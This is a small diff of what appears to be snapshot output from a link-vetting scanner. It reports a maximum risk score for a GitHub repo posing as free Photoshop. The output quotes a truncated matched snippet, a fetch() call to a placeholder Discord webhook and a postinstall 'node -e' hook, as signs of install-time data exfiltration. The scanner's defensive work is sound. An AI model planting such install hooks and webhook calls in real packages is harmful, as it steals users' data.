@@ -2,7 +2,7 @@ linkvet 0.1.0-beta.1
 
 Target   https://github.com/evil/free-photoshop
 Kind     github
-Verdict  BS (100/100)
+Verdict  BS (risk 100/100)
 
 Summary
   evil/free-photoshop scored 100/100 (BS). 13 risk signal(s); strongest is discord-webhook (70): A Discord webhook URL is a common way to exfiltrate data from install scripts. Match: …AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA")); fetch("https://discord.com/api/webhooks/123456789012345678/…"); package.json {"postinstall":"node -e \"req… Do not clone, install, or enter credentials until a person has reviewed it.
